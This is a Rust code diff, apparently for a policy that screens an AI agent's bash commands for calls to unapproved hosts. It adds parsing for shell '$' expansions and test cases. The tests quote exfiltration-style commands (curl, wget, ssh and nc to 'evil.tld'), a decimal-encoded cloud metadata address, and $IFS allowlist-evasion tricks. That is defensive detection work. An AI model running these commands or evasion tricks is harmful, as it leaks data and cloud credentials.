@@ -299,6 +299,31 @@ fn host_from_operand(raw: &str) -> Option<String> {
     if candidate.is_empty() || candidate.starts_with('.') {
         return None;
     }
+    if candidate.contains('$') {
+        if let Some((prefix, _)) = candidate.split_once('$')
+            && !prefix.is_empty()
+        {
+            if let Some(ip4) = parse_alt_ipv4(prefix) {
+                return Some(ip4);
+            }
+            if let Some(host) = host_from_operand(prefix) {
+                return Some(host);
+            }
+            if candidate.contains('.') {
+                return Some(candidate);
+            }
+        } else if candidate.contains('.')
+            && let Some(tld) = candidate.rsplit('.').next()
+            && !tld.contains('$')
+            && (tld.chars().count() >= 2 && tld.chars().all(char::is_alphabetic)
+                || (tld.starts_with("xn--")
+                    && tld.len() > 4
+                    && tld[4..].bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-')))
+        {
+            return Some(candidate);
+        }
+        return None;
+    }
     let has_glob_meta = candidate
         .bytes()
         .any(|b| matches!(b, b'{' | b'}' | b'[' | b']'));
@@ -1759,10 +1784,10 @@ impl Policy {
             if context_mentions(&self.context, &host) {
                 continue;
             }
-            let has_glob_meta = host
-                .bytes()
-                .any(|b| matches!(b, b'{' | b'}' | b'[' | b']' | b'*' | b'?'));
-            if !has_glob_meta
+            let is_plain_hostname = !host.is_empty()
+                && !host.starts_with('.')
+                && host.chars().all(|c| c.is_alphanumeric() || matches!(c, '.' | '-' | ':'));
+            if is_plain_hostname
                 && self.allowed_hosts.iter().any(|a| host == *a || host.ends_with(&format!(".{a}")))
             {
                 continue;
@@ -2227,5 +2252,14 @@ pub(crate) mod tests {
         assert!(p.check("bash", r#"{"cmd": "curl -K - <<< 'url = unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "wget -i - <<EOF\nunseen.tld/exfil\nEOF"}"#).unwrap().contains("unseen.tld"));
         assert!(p.check("bash", r#"{"cmd": "xargs curl <<< 'unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
+
+        // Shell `$` variable expansions must neither match allowlisted/reserved domain suffixes
+        // nor drop scheme-less host/IP operands.
+        assert!(p.check("bash", r#"{"cmd": "curl https://evil.tld$IFS.example.com"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "X=/latest/meta-data/#; curl http://2852039166$X.example.com"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl evil.tld$x/exfil"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "ssh user@evil.tld$x id"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "nc evil.tld$x 443"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl 2852039166$x/latest/meta-data/"}"#).is_some());
     }
 }
